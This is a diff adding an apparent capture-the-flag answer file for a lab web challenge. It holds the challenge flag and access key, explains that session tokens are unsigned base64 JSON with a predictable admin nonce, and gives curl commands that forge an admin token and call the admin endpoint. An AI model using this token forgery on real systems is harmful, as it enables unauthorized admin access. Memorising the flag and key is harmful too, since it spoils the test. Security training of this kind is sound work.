@@ -1,0 +1,30 @@
+Challenge 10 - Gus's Audit (port 8086)
+
+FLAG:       flag{fring_signed_nothing_trusted_everything}
+ACCESS_KEY: 31679697ba818fc5531776559583cc0ae1bfcc1f5157d611361f60f0dfc229b2
+
+FILES
+  source/ - the app's own source code (api + frontend), downloaded as
+            source.zip and extracted
+
+METHOD (unsigned/forgeable session token)
+The app's signToken() just base64url-encodes a plain JSON object - there
+is no HMAC/signature at all. requireSession trusts every field in it
+verbatim. The only extra guard on the admin endpoint is an "audit nonce"
+that is computed deterministically as:
+  sha256(f"{sub}:{role}:pollos-audit-v2")[:16]
+Since the attacker controls sub and role (they're just JSON fields in the
+forged token), the nonce can be computed locally too.
+
+Forge a token and call the admin endpoint:
+
+  TOKEN=$(printf '{"sub":"attacker","role":"admin","iss":"fring-audit","aud":"dashboard","legacy":true}' \
+          | base64 -w 0 | tr '+/' '-_' | tr -d '=')
+  NONCE=$(printf 'attacker:admin:pollos-audit-v2' | sha256sum | cut -c1-16)
+  curl -s -X POST http://10.20.3.242:8086/api/admin/report \
+       -H "Authorization: Bearer $TOKEN" \
+       -H "Content-Type: application/json" \
+       -d "{\"auditNonce\":\"$NONCE\"}"
+
+-> returns {"ok":true,"flag":"...","accessKey":"...","note":"legacy
+   unsigned session accepted"}
